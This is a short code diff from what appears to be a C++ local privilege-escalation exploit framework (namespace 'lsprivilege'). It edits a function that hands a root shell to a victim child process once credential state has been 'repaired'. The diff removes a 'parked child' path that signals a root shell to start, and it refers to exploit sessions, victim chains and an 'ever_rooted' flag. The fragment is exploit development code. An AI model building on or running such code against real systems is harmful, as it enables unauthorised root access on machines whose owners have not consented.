@@ -32,12 +32,10 @@ namespace lsprivilege::session::frontend {
     StageResult run_root_child_handoff(ExploitSession &session, const VictimChain &chain) {
         const int32_t child_alive = chain.child_alive;
         const int32_t ever_rooted = chain.ever_rooted;
-        /* SESSION-02: the victim protocol pipes and parked handoff state are owned
-         * by the session; the child pid is owned by the victim context. */
+        /* SESSION-02: the victim protocol pipes are owned by the session; the
+         * child pid is owned by the victim context. */
         victim::VictimContext &pipes = session.victim;
         const pid_t child = pipes.child();
-        pid_t &parked_child = session.parked_victim;
-        support::UniqueFd &parked_cmd_w = session.parked_victim_cmd;
 
         /* Let the repaired credential and reclaimed waiter state settle before
          * dispatching the root handoff. */
@@ -63,12 +61,6 @@ namespace lsprivilege::session::frontend {
                 }
                 pipes.mark_child_exited();
             }
-            parked_cmd_w.reset();
-        } else if (parked_child > 0) {
-            if (write(parked_cmd_w.get(), "G", 1) != 1)
-                pr_warning("failed to start root shell (parked child exited)\n");
-            parked_cmd_w.reset();
-            waitpid(parked_child, nullptr, WNOHANG);
         } else {
             pr_warning("skipping handoff: child died during W3\n");
         }
